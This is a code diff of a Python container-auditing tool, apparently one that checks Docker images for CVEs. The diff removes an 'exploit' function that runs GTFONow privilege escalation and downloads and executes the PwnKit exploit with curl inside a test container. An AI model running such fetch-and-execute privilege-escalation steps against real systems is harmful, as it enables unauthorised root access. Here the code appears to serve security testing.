@@ -13,9 +13,6 @@
 # Copyright (c) 2025 Dimitri Simon
 # 
 ################################################################################
-
-import io
-import tarfile
 from tqdm import tqdm
 import json
 from packaging.version import Version
@@ -212,50 +209,3 @@ def pip_audit(container: object, update: str, install_pip_dep: str, py_version: 
 				"cves": cves_pkg
 			})
 	return cves_json
-
-def exploit(container: object, py_has: bool):
-	container_exec_run(
-		container, [
-			"apt install -y python3",
-			"adduser user1000 --disabled-password",
-			"su user1000",
-		],
-		desc = "Setting up non-sudo user"
-	)
-	# if py_has:
-	def copy_to_container(container: object, src: str, dst_dir: str):
-		""" src shall be an absolute path """
-		stream = io.BytesIO()
-		with tarfile.open(fileobj=stream, mode='w|') as tar, open(src, 'rb') as f:
-			info = tar.gettarinfo(fileobj=f)
-			info.name = os.path.basename(src)
-			tar.addfile(info, f)
-
-		container.put_archive(dst_dir, stream.getvalue())
-
-	copy_to_container(container, os.path.abspath("src/exploit/gtfonow.py"), "/home/user1000")
-	exit_code, output = container.exec_run("ls -l", workdir="/home/user1000")
-	print(output.decode("unicode_escape").strip())
- 
-	output = container_exec_run(
-		container,
-		"python3 gtfonow.py --auto --level 2 --risk 2 --command whoami",
-		desc = "Testing GTFNow",
-		workdir = "/home/user1000"
-	)
-	print("GTFONow:", output.decode("unicode_escape").strip())
-	
-	arch = ""
-	exit_code, output = container.exec_run("uname -m")
-	if output.decode("unicode_escape").strip() != "x86_64":
-		arch = "32"
-	output = container_exec_run(
-		container, [
-			f"curl -fsSL https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit{arch} -o PwnKit",
-			"chmod +x ./PwnKit",
-			"./PwnKit whoami"
-		],
-		desc = "Testig PwnKit",
-		workdir="/home/user1000"
-	)
-	print("GTFONow:", output.decode("unicode_escape").strip())
